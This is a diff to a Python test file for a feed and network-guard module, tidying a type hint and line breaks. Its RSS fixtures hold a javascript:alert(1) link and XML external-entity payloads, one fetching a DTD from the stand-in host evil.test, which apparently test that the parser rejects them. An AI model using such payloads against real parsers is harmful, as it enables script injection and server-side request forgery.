@@ -4,7 +4,7 @@ SSRF guard, webhooks (auth, limits, events), local files (no traversal), setting
 from __future__ import annotations
 
 import json
-from collections.abc import Sequence
+from collections.abc import Awaitable, Callable, Sequence
 from datetime import UTC, datetime
 from pathlib import Path
 
@@ -39,7 +39,7 @@ from pixelhub.providers.netguard import BlockedURLError
 NOW = datetime(2026, 11, 29, 12, 0, tzinfo=UTC)
 
 
-def resolver_for(address: str):  # type: ignore[no-untyped-def]
+def resolver_for(address: str) -> Callable[[str, int], Awaitable[Sequence[str]]]:
     async def resolve(_host: str, _port: int) -> Sequence[str]:
         return [address]
 
@@ -52,7 +52,8 @@ RSS = b"""<?xml version="1.0" encoding="UTF-8"?>
 <rss version="2.0" xmlns:dc="http://purl.org/dc/elements/1.1/"><channel>
 <title>Example &amp; News</title>
 <item><title>First <b>story</b></title><link>https://example.com/1</link>
-<pubDate>Sun, 29 Nov 2026 10:00:00 GMT</pubDate><description>&lt;p&gt;Hello&lt;/p&gt;</description></item>
+<pubDate>Sun, 29 Nov 2026 10:00:00 GMT</pubDate>
+<description>&lt;p&gt;Hello&lt;/p&gt;</description></item>
 <item><title><![CDATA[Second: caf\xc3\xa9]]></title><link>javascript:alert(1)</link></item>
 <item><title></title></item>
 </channel></rss>"""
@@ -109,7 +110,8 @@ def test_rss_atom_and_rdf_parse() -> None:
         b"""<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % p SYSTEM "http://evil.test/x.dtd"> %p;]>
         <rss><channel/></rss>""",
         # Unparsed entity.
-        b"""<?xml version="1.0"?><!DOCTYPE r [<!NOTATION n SYSTEM "x"><!ENTITY u SYSTEM "y" NDATA n>]>
+        b"""<?xml version="1.0"?>
+        <!DOCTYPE r [<!NOTATION n SYSTEM "x"><!ENTITY u SYSTEM "y" NDATA n>]>
         <rss/>""",
     ],
 )
